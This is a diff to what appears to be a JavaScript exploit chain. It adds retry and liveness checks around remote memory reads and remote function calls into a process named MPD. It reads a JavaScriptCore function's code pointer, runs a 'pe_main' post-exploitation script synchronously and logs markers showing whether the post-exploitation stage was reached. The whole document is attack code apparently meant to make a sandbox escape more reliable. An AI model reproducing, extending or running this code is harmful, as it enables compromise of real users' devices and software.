@@ -6691,6 +6691,14 @@
   function mpd_malloc(sz) {
     return mpd_fcall(CALLOC, sz, 1n);
   }
+  function mpd_quick_ping(timeout_ms = 5000n) {
+    let ret = mpd_fcall(CALLOC, 1n, 1n, 0n, 0n, 0n, 0n, 0n, 0n, timeout_ms);
+    return ret !== 0xDEADn;
+  }
+  function mpd_is_alive() {
+    let ret = mpd_fcall(CALLOC, 1n, 1n, 0n, 0n, 0n, 0n, 0n, 0n, 10000n);
+    return ret !== 0xDEADn;
+  }
   let mpd_memwrite_page_remote = 0n;
   let mpd_memwrite_page_local = 0n;
   function mpd_memwrite(remote_addr, local_addr, sz) {
@@ -7265,9 +7273,40 @@
     LOG("[DIAG] spawn_pe: step 3 - alloc ctx");
     let ctx = mpd_objc_alloc_init(mpd_jsc_class);
     LOG("[DIAG] spawn_pe: step 4 - get isNaN");
+    for (let attempt = 0; attempt < 3; attempt++) {
+      if (mpd_is_alive()) {
+        LOG("[DIAG] MPD alive, proceeding with step 4");
+        break;
+      }
+      LOG(`[DIAG] MPD not responding, attempt ${attempt + 1}/3, re-fetching surface...`);
+      let new_remote = uread64(surface_address + 0x8n);
+      if (new_remote !== 0n && new_remote !== 0xDEADn) {
+        surface_address_remote = new_remote;
+        LOG(`[DIAG] surface_address_remote refreshed: ${new_remote.hex()}`);
+      }
+      if (attempt === 2) {
+        LOG("[DIAG] MPD dead after 3 attempts, aborting spawn_pe");
+        return;
+      }
+    }
     let isnan_value = mpd_objectForKeyedSubscript(ctx, "isNaN");
+    if (!mpd_quick_ping()) {
+      LOG("[DIAG] MPD died after get isNaN, retry...");
+      if (!mpd_quick_ping(15000n)) {
+        LOG("[DIAG] MPD permanently dead after get isNaN, aborting");
+        return;
+      }
+    }
     let isnan_func_addr = mpd_read64(isnan_value + 0x8n);
+    if (!mpd_quick_ping()) {
+      LOG("[DIAG] MPD died after read isnan_func_addr, aborting");
+      return;
+    }
     let isnan_executable_addr = mpd_read64(isnan_func_addr + 0x18n);
+    if (!mpd_quick_ping()) {
+      LOG("[DIAG] MPD died after read isnan_executable_addr, aborting");
+      return;
+    }
     let isnan_code_ptr = isnan_executable_addr + 0x28n;
     LOG("[DIAG] spawn_pe: step 5 - evaluateScript pe_stage_1");
     mpd_evaluateScript(ctx, pe_stage_1_cfstring);
@@ -7443,9 +7482,36 @@
     }
     LOG("[DIAG] spawn_pe: step 11 - increase stack limit for pe_main");
     mpd_increase_stack_limit();
-    LOG("[MPD] about to call mpd_evaluateScript_nowait_exit...");
-    mpd_evaluateScript_nowait_exit(ctx, pe_main_cfstring);
-    LOG("[MPD] mpd_evaluateScript_nowait_exit returned");
+    LOG("[MPD] about to call mpd_evaluateScript (synchronous) for pe_main...");
+    try {
+      mpd_evaluateScript(ctx, pe_main_cfstring);
+      LOG("[MPD] mpd_evaluateScript completed successfully");
+    } catch (e) {
+      LOG("[MPD] mpd_evaluateScript threw: " + e);
+    }
+    // Read back pe_main.js execution markers
+    let pe_marker0 = mpd_read64(new_func_offsets_buffer + 0x3F00n);
+    LOG(`[MPD] pe_main markers: [0x3F00]=${pe_marker0.hex()}`);
+    switch(pe_marker0) {
+      case 0x4141414141414141n:
+        LOG("[MPD] pe_main: pe() returned OK [AAAA]");
+        break;
+      case 0x4242424242424242n:
+        LOG("[MPD] pe_main: Post-Exploitation stage reached [BBBB]");
+        break;
+      case 0x4444444444444444n:
+        LOG("[MPD] pe_main: reached exit/complete [DDDD]");
+        break;
+      case 0x4552524f52454545n:
+        LOG("[MPD] pe_main: ERROR thrown in main try block [EERROR]");
+        break;
+      default:
+        if (pe_marker0 == 0x444941475f4f4b6en || pe_marker0 == 0x4545454545454545n) {
+          LOG("[MPD] pe_main marker still has pe_diag value - pe_main may not have written");
+        } else {
+          LOG(`[MPD] pe_main marker unknown: 0x${pe_marker0.toString(16)}`);
+        }
+    }
     LOG("[DIAG] spawn_pe: done");
   }
   LOG("[DIAG] main flow: starting sbx1sbx1_interval");
